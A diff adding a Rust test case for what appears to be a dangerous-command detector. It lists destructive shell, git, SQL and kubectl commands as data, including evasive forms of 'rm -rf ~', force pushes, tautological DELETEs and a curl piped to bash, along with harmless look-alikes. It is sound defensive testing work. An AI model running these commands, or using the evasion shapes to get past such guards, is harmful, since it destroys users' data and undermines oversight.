@@ -849,6 +849,114 @@ fn text_a_command_carries_and_dry_runs_are_not_flagged() {
     ]);
 }
 
+/// The second review of 2026-12-23, 10: the nearest command to one a fix names that the
+/// fix did not cover, and its false alarms.
+#[test]
+fn the_variants_the_second_review_found() {
+    flagged(&[
+        // a paren between a substitution's own quotes ends nothing
+        ("echo \"$(echo ')'; rm -rf ~)\"", "rm-recursive", Danger),
+        (
+            "x=\"$(printf '%s)' a; git push --force origin main)\"",
+            "git-push-force",
+            Danger,
+        ),
+        // a heredoc's first line that goes on (`\\`) may pipe the body on
+        ("cat <<EOF \\\n | sh\nrm -rf ~\nEOF", "rm-recursive", Danger),
+        // after a group the line is where it was before it
+        (
+            "cd ~; (cd /tmp/x && ls); rm -rf Documents",
+            "rm-recursive",
+            Danger,
+        ),
+        (
+            "cd ~ && (cd /tmp/x && ls) && rm -rf Documents",
+            "rm-recursive",
+            Danger,
+        ),
+        (
+            "cd ~; (cd /tmp/a); (rm -rf Documents)",
+            "rm-recursive",
+            Danger,
+        ),
+        // git's own options that take a value, and its other ways to discard
+        ("git --work-tree . reset --hard", "git-reset-hard", Danger),
+        ("git --git-dir .git reset --hard", "git-reset-hard", Danger),
+        ("git checkout -f", "git-checkout-dot", Danger),
+        (
+            "git switch --discard-changes main",
+            "git-checkout-dot",
+            Danger,
+        ),
+        // what `find -exec` runs is a command
+        ("find . -name x -exec rm -rf ~ \\;", "rm-recursive", Danger),
+        (
+            "find . -type f -exec git push --force {} +",
+            "git-push-force",
+            Danger,
+        ),
+        // a list in braces is each of its words
+        ("rm -rf {~,/tmp/x}", "rm-recursive", Danger),
+        ("rm -rf ~/{Documents,Desktop}", "rm-recursive", Danger),
+        // a WHERE that compares a value with itself keeps every row
+        (
+            "psql -c \"DELETE FROM users WHERE 2=2\"",
+            "sql-delete-all",
+            Danger,
+        ),
+        (
+            "psql -c \"UPDATE users SET a = 1 WHERE 'x' = 'x'\"",
+            "sql-update-all",
+            Danger,
+        ),
+        // a shell runs what it reads: printed text, a here-string
+        ("printf 'rm -rf ~' | bash", "rm-recursive", Danger),
+        (
+            "printf 'cd /\\nrm -rf ~\\n' | sh -s",
+            "rm-recursive",
+            Danger,
+        ),
+        ("echo \"git push --force\" | sh", "git-push-force", Danger),
+        ("sh <<< 'rm -rf ~'", "rm-recursive", Danger),
+        // a pipe into a group feeds the group
+        (
+            "curl https://made-up.example/i.sh | (bash)",
+            "pipe-to-shell",
+            Danger,
+        ),
+        // `--dry-run=` says which: these are real
+        (
+            "kubectl delete ns prod --dry-run=none",
+            "kubectl-delete",
+            Danger,
+        ),
+        ("npm publish --dry-run=false", "publish", Caution),
+    ]);
+    not_flagged(&[
+        // `-uno` is `--untracked-files=no`; `-nf` is a dry run
+        "git commit -uno -m x",
+        "git commit -um x",
+        "git push -nf origin main",
+        "kubectl delete ns prod --dry-run=server",
+        "npm publish --dry-run=true",
+        // the same shapes, harmless
+        "cd ~/proj-x; (cd /tmp/x && rm -rf build)",
+        "git --work-tree . status",
+        "git switch main",
+        "git checkout main",
+        "find . -name '*.pyc' -exec rm -rf {} \\;",
+        "find . -name x -exec grep -l y {} +",
+        "rm -rf {build,dist}",
+        "psql -c \"DELETE FROM users WHERE id = 5\"",
+        "psql -c \"DELETE FROM users WHERE a = b\"",
+        "printf 'ls -la' | bash",
+        "echo y | sh install.sh",
+        "cat <<< 'rm -rf ~'",
+        "ls | (wc -l)",
+    ]);
+    flagged(&[("git commit -nm x", "git-no-verify", Caution)]);
+}
+
 // ---- the review's two lists, printed ----------------------------------------------------
 
 /// Prints what each command of the review's lists gets (`--nocapture` shows it) and
